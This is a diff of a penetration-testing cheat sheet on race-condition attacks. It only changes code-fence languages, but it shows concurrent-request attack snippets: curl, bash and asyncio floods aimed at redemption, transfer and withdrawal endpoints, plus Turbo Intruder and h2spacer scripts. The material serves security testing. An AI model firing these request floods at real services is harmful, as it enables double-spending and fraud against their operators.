@@ -40,19 +40,19 @@ A race condition occurs when overlapping operations violate a rule that would ho
 <summary>Parallel Request Techniques</summary>
 
 {% code title="Curl parallel mode — same request 50x simultaneously" overflow="wrap" %}
-```text
+```bash
 curl --parallel --parallel-max 50 -X POST https://target/api/redeem -d "code=GIFT123" -H "Cookie: session=abc" url url url
 ```
 {% endcode %}
 
 {% code title="Bash fork bomb — 100 concurrent requests" overflow="wrap" %}
-```text
+```bash
 for i in $(seq 1 100); do curl -s -X POST https://target/api/transfer -d "amount=1&to=attacker" -H "Cookie: sess=abc" & done; wait
 ```
 {% endcode %}
 
 {% code title="Python asyncio — 100 concurrent POST requests" overflow="wrap" %}
-```text
+```python
 import asyncio, aiohttp
 async def race():
   async with aiohttp.ClientSession() as s:
@@ -74,7 +74,7 @@ Promise.all(Array(50).fill().map(() => fetch("/api/withdraw", {method:"POST",bod
 <summary>Turbo Intruder (Burp Extension)</summary>
 
 {% code title="Turbo Intruder — gate-based race (all requests released simultaneously)" overflow="wrap" %}
-```text
+```python
 def queueRequests(target, wordlists):
   engine = RequestEngine(endpoint=target.endpoint, concurrentConnections=50, requestsPerConnection=1, pipeline=False)
   for i in range(50):
@@ -84,7 +84,7 @@ def queueRequests(target, wordlists):
 {% endcode %}
 
 {% code title="Turbo Intruder — HTTP pipelining (single connection, 50 pipelined requests)" overflow="wrap" %}
-```text
+```python
 def queueRequests(target, wordlists):
   engine = RequestEngine(endpoint=target.endpoint, concurrentConnections=1, requestsPerConnection=50, pipeline=True)
   for i in range(50):
@@ -179,7 +179,7 @@ POST /api/2fa/verify
 {% endcode %}
 
 {% code title="h2spacer — purpose-built HTTP/2 race condition tool" overflow="wrap" %}
-```text
+```bash
 # h2spacer tool:
 python3 h2spacer.py -u https://target/api/redeem -m POST -d "code=GIFT" -H "Cookie: s=abc" -t 50
 ```
